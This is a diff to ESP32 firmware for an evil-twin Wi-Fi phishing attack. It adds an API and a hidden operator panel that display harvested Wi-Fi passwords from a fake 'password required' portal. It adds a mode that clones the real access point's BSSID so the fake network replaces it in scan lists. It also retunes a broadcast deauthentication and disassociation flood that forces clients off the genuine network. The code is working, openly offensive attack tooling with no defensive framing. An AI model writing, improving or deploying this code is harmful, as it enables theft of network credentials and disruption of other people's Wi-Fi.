@@ -62,6 +62,29 @@ String htmlEscape(const String &in) {
   return out;
 }
 
+String jsonEscape(const String &in) {
+  String out;
+  out.reserve(in.length() + 8);
+  for (size_t i = 0; i < in.length(); i++) {
+    char c = in[i];
+    if (c == '"' || c == '\\') {
+      out += '\\';
+      out += c;
+    } else if (c == '\n') {
+      out += "\\n";
+    } else if (c == '\r') {
+      out += "\\r";
+    } else if ((uint8_t)c < 0x20) {
+      char b[7];
+      snprintf(b, sizeof(b), "\\u%04x", (uint8_t)c);
+      out += b;
+    } else {
+      out += c;
+    }
+  }
+  return out;
+}
+
 void saveCred(const String &ssid, const String &pass) {
   Preferences p;
   if (!p.begin("cydsavedLogins", false)) return;
@@ -73,6 +96,31 @@ void saveCred(const String &ssid, const String &pass) {
   if (log.length() > 3500) log = log.substring(log.length() - 3000);
   p.putString("log", log);
   p.end();
+}
+
+// Same log, rendered as JSON for the live side panel on the portal page.
+String credsJson() {
+  Preferences p;
+  String out = "{\"n\":0,\"items\":[";
+  if (!p.begin("cydsavedLogins", true)) return out + "]}";
+  String log = p.getString("log", "");
+  p.end();
+  int n = 0, start = 0;
+  while (start < (int)log.length()) {
+    int nl = log.indexOf('\n', start);
+    if (nl < 0) nl = log.length();
+    String line = log.substring(start, nl);
+    start = nl + 1;
+    if (!line.length()) continue;
+    int bar = line.indexOf(" | ");
+    String s = bar < 0 ? line : line.substring(0, bar);
+    String v = bar < 0 ? String("") : line.substring(bar + 3);
+    if (n) out += ",";
+    out += "{\"s\":\"" + jsonEscape(s) + "\",\"p\":\"" + jsonEscape(v) + "\"}";
+    n++;
+  }
+  out += "],\"n\":" + String(n) + "}";
+  return out;
 }
 
 int scanNets(Net *nets, int maxN) {
@@ -1089,6 +1137,7 @@ button:active{transform:translateY(1px)}
 color:#a3182f;font-size:12px;display:%ERRSTYLE%}
 .foot{margin-top:20px;color:#8198ab;font-size:10px;text-align:center;letter-spacing:.08em}
 </style></head><body>
+%PANEL%
 <div class="card">
 <div class="brand"><div class="mark"><svg viewBox="0 0 24 24"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M5.5 12.6c3.6-2.9 9.4-2.9 13 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M9 16.4c1.8-1.4 4.2-1.4 6 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><circle cx="12" cy="19.5" r="1.5" fill="#fff"/></svg></div><h1>Wi-Fi password required</h1></div>
 <div class="sub">Enter the password for <b>%SSID%</b> to continue on this device.</div>
@@ -1124,6 +1173,7 @@ border-radius:8px;background:#f6fafd;margin-bottom:9px;font-size:13px}
 .v{font-weight:700;color:#17364f;word-break:break-all;text-align:right;max-width:65%}
 .foot{margin-top:18px;color:#8198ab;font-size:10px;text-align:center;letter-spacing:.08em}
 </style></head><body>
+%PANEL%
 <div class="card">
 <div class="mark"><svg viewBox="0 0 24 24"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M5.5 12.6c3.6-2.9 9.4-2.9 13 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M9 16.4c1.8-1.4 4.2-1.4 6 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><circle cx="12" cy="19.5" r="1.5" fill="#fff"/></svg></div>
 <h1>Connected</h1>
@@ -1132,6 +1182,34 @@ border-radius:8px;background:#f6fafd;margin-bottom:9px;font-size:13px}
 <div class="kv"><span class="k">Password</span><span class="v">%PASS%</span></div>
 <div class="foot">%IP%</div>
 </div></body></html>)HTML";
+
+// Side panel with the live capture list, injected only when the page is
+// opened with ?panel=1 so a visitor who just types the portal address never
+// sees what has already been collected.
+static const char PANEL_HTML[] PROGMEM = R"HTML(
+<style>
+#capp{position:fixed;right:0;top:0;bottom:0;width:250px;background:#07141c;border-left:1px solid #16384a;
+color:#7fe7c4;font:11px/1.55 ui-monospace,Menlo,Consolas,monospace;padding:14px 12px;overflow:auto;z-index:99}
+#capp .hd{font-size:10px;letter-spacing:.18em;color:#3f7d92;margin-bottom:10px}
+#capp .row{border-bottom:1px solid #102a36;padding:6px 0}
+#capp b{display:block;color:#bff5e2;font-weight:600;word-break:break-all}
+#capp span{color:#ffcf6b;word-break:break-all}
+#capp i{color:#2d5a6b}
+@media(max-width:700px){#capp{position:static;width:auto;border-left:0;border-top:1px solid #16384a}}
+</style>
+<aside id="capp"><div class="hd">CAPTURED <span id="capn">0</span></div><div id="capl"><i>listening</i></div></aside>
+<script>
+function esc(s){return String(s).replace(/[&<>"]/g,function(c){return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]})}
+function pollCap(){
+  fetch('/api/captured').then(function(r){return r.json()}).then(function(d){
+    document.getElementById('capn').textContent=d.n;
+    var h='';
+    for(var i=0;i<d.items.length;i++){h+='<div class="row"><b>'+esc(d.items[i].s)+'</b><span>'+esc(d.items[i].p)+'</span></div>'}
+    document.getElementById('capl').innerHTML=h||'<i>listening</i>';
+  }).catch(function(){});
+}
+pollCap();setInterval(pollCap,2500);
+</script>)HTML";
 
 // ---------------------------------------------------------------------------
 // Social-login portal pages. Each provider gets its real layout, colors,
@@ -1538,14 +1616,21 @@ void portalTest(UI &ui) {
   // default for SAME NAME, because otherwise Android reports "unable to
   // connect" and falls straight back to the protected AP.
   String shownSsid = apSsid;
+  bool cloneBssid = false;
   if (mode != 2) {
-    static const char *twinNames[] = {"SAME NAME", "INVISIBLE", "GUEST SUFFIX"};
-    int twin = ui.menu("TWIN SSID", twinNames, 3, true);
+    static const char *twinNames[] = {"SAME NAME", "INVISIBLE", "GUEST SUFFIX",
+                                      "CLONE BSSID"};
+    int twin = ui.menu("TWIN SSID", twinNames, 4, true);
     if (twin < 0) {
       WiFi.mode(WIFI_OFF);
       return;
     }
-    if (twin <= 1) {
+    if (twin == 3) {
+      size_t n = utf8Trim(apSsid.c_str(), 32);
+      apSsid = apSsid.substring(0, n);
+      shownSsid = apSsid;
+      cloneBssid = true;
+    } else if (twin <= 1) {
       size_t n = utf8Trim(apSsid.c_str(), 30);
       apSsid = apSsid.substring(0, n);
       shownSsid = apSsid;
@@ -1581,6 +1666,17 @@ void portalTest(UI &ui) {
   WiFi.mode(WIFI_AP);
   WiFi.setSleep(false);
   WiFi.setAutoReconnect(false);
+
+  // Identical SSID and BSSID collapses the clone and the real AP into a
+  // single entry in the phone's scan list, so there is nothing extra to see
+  // and nothing extra to pick. Nothing on this board can stop the real AP
+  // from beaconing; this is the closest thing to making it disappear.
+  if (cloneBssid) {
+    uint8_t m[6];
+    memcpy(m, target.bssid, 6);
+    esp_err_t e = esp_wifi_set_mac(WIFI_IF_AP, m);
+    Serial.printf("[PORTAL] clone bssid err=%d\n", (int)e);
+  }
 
   IPAddress portalIp(192, 168, 4, 1);
   WiFi.softAPConfig(portalIp, portalIp, IPAddress(255, 255, 255, 0));
@@ -1660,6 +1756,8 @@ void portalTest(UI &ui) {
 
   auto sendWifi = [&](bool bad) {
     String page = FPSTR(WIFI_PASS_HTML);
+    page.replace("%PANEL%", server.hasArg("panel") ? String(FPSTR(PANEL_HTML))
+                                                   : String());
     page.replace("%SSID%", escSsid);
     page.replace("%ARSTYLE%", arabicSsid ? "block" : "none");
     page.replace("%ARABIC%",
@@ -1673,6 +1771,8 @@ void portalTest(UI &ui) {
 
   auto sendCaptured = [&](const String &user, const String &pass) {
     String page = FPSTR(CAPTURE_HTML);
+    page.replace("%PANEL%", server.hasArg("panel") ? String(FPSTR(PANEL_HTML))
+                                                   : String());
     page.replace("%SSID%", escSsid);
     page.replace("%USER%", user.length() ? htmlEscape(user) : String("-"));
     page.replace("%PASS%", htmlEscape(pass));
@@ -1746,6 +1846,11 @@ void portalTest(UI &ui) {
     });
   }
 
+  server.on("/api/captured", HTTP_GET, [&]() {
+    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
+    server.send(200, "application/json", credsJson());
+  });
+
   server.on("/login", HTTP_GET, [&]() {
     server.sendHeader("Location", "/", true);
     server.send(302, "text/plain", "");
@@ -1787,12 +1892,20 @@ void portalTest(UI &ui) {
   dns.start(53, "*", WiFi.softAPIP());
   server.begin();
 
-  if (doDeauth) startClientSniff(true, target.bssid, channel);
+  if (doDeauth) {
+    // Broadcast-only on purpose. A filtered sniffer plus a unicast sweep
+    // every 80 ms fired hundreds of frames a second and starved the softAP
+    // until the clone dropped off the air. One broadcast burst from the real
+    // BSSID is what the reference firmware ships, and it leaves the AP
+    // enough airtime to keep serving the captive page.
+    esp_wifi_set_promiscuous(false);
+    esp_wifi_set_promiscuous_rx_cb(nullptr);
+  }
   uint16_t seq = 0;
   uint32_t lastDisassoc = 0;
   uint32_t pauseUntil = 0;
   int joined = 0;
-  bool broadcastOk = false;
+  bool kickQuiet = false;
   int lastHits = -1;
   uint32_t lastDraw = 0;
   const char *modeName =
@@ -1812,42 +1925,20 @@ void portalTest(UI &ui) {
     // that kills the join -> in-flight deauth -> retry thrash. A fresh hit
     // also extends the window so the page can render and post.
     if (doDeauth) {
-      if (hits != lastHits) pauseUntil = millis() + 9000;
+      if (hits != lastHits) pauseUntil = millis() + 7000;
 
       wifi_sta_list_t staList;
       memset(&staList, 0, sizeof(staList));
-      if (esp_wifi_ap_get_sta_list(&staList) == ESP_OK) {
-        if (staList.num > 0) {
-          joined = staList.num;
-        } else {
-          joined = 0;
-        }
-      }
-      broadcastOk = ((int32_t)(millis() - pauseUntil) >= 0);
+      if (esp_wifi_ap_get_sta_list(&staList) == ESP_OK) joined = staList.num;
+      kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
     }
 
-    // Keep unicast deauth running even while the clone has a client: the
-    // sniffer is filtered to the real AP, so this only touches stations still
-    // hanging on the protected network. Broadcast is held back while someone
-    // is on the clone, otherwise it would knock the portal visitor off too.
-    if (doDeauth && millis() - lastDisassoc > 80) {
+    // Portal-safe cadence: one broadcast burst every 130 ms. The old loop
+    // fired up to eighty unicast bursts plus ten broadcast reasons every
+    // 80 ms, which starved the softAP's beacon queue and made the clone
+    // disappear after a minute or two.
+    if (doDeauth && !kickQuiet && millis() - lastDisassoc >= 130) {
       lastDisassoc = millis();
-
-      ClientInfo snap[80];
-      int n = copyClients(snap, 80);
-      if (n > 0) {
-        // The AP is already pinned to this channel. Re-setting it here can
-        // restart the softAP and make the clone vanish after a minute or two.
-        gSniffCh = channel;
-        for (int i = 0; i < n; i++) {
-          sendDeauthBurst(snap[i].mac, snap[i].ap, 0, seq);
-        }
-      }
-
-      // Broadcast from the real BSSID every cycle as well. This is what makes
-      // the protected network drop out of nearby scans: the phone cannot hold
-      // a beacon from an AP that is continuously deauthenticating. The clone
-      // has a different BSSID, so its clients ignore these frames.
       uint8_t f[26] = {
           0xC0, 0x00, 0x3a, 0x01,
           0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
@@ -1856,12 +1947,14 @@ void portalTest(UI &ui) {
           0xF0, 0xFF, 0x07, 0x00};
       memcpy(f + 10, target.bssid, 6);
       memcpy(f + 16, target.bssid, 6);
-      static const uint8_t reasons[10] = {0x01, 0x04, 0x06, 0x07, 0x08,
-                                           0x0A, 0x0D, 0x0F, 0x12, 0x28};
-      for (int r = 0; r < 10; r++) {
-        f[24] = reasons[r];
-        rawTx(f, sizeof(f));
-      }
+      static const uint8_t reasons[4] = {0x07, 0x01, 0x03, 0x04};
+      f[24] = reasons[(millis() / 130) & 3];
+      for (int r = 0; r < 3; r++) rawTx(f, sizeof(f));
+      uint8_t dis[26];
+      memcpy(dis, f, sizeof(dis));
+      dis[0] = 0xA0;
+      dis[24] = 0x08;
+      rawTx(dis, sizeof(dis));
     }
 
     if (hits != lastHits || millis() - lastDraw > 1200) {
@@ -1886,8 +1979,8 @@ void portalTest(UI &ui) {
       if (doDeauth) {
         t.setTextColor(C_MUTED, C_BG);
         t.drawString("DISASSOC", 12, 112, 1);
-        t.setTextColor(broadcastOk ? C_GREEN : C_AMBER, C_BG);
-        t.drawString(broadcastOk ? "KICKING" : "QUIET", 12, 124, 2);
+        t.setTextColor(kickQuiet ? C_AMBER : C_GREEN, C_BG);
+        t.drawString(kickQuiet ? "QUIET" : "KICKING", 12, 124, 2);
 
         t.setTextColor(C_MUTED, C_BG);
         t.drawString("JOINED", 190, 112, 1);
@@ -1920,15 +2013,13 @@ void portalTest(UI &ui) {
         for (int i = 0; i < visitorCount && i < 2; i++) {
           static const char *osName[] = {"?", "ANDROID", "IOS", "WINDOWS",
                                          "MAC", "LINUX"};
-          uint8_t a = (visitors[i].ip >> 24) & 0xFF;
-          uint8_t b = (visitors[i].ip >> 16) & 0xFF;
-          uint8_t c = (visitors[i].ip >> 8) & 0xFF;
-          uint8_t d = visitors[i].ip & 0xFF;
+          uint8_t *o = (uint8_t *)&visitors[i].ip;
           uint8_t os = visitors[i].os < 6 ? visitors[i].os : 0;
+          bool live = (millis() - visitors[i].last) < 12000;
           char vb[42];
-          snprintf(vb, sizeof(vb), "%u.%u.%u.%u %s %s", a, b, c, d, osName[os],
-                   joined > 0 ? "JOINED" : "seen");
-          t.setTextColor(joined > 0 ? C_GREEN : C_AMBER, C_BG);
+          snprintf(vb, sizeof(vb), "%u.%u.%u.%u %s %s", o[0], o[1], o[2], o[3],
+                   osName[os], live ? "JOINED" : "seen");
+          t.setTextColor(live ? C_GREEN : C_AMBER, C_BG);
           t.drawString(vb, 12, 201 + i * 11, 1);
         }
       } else {
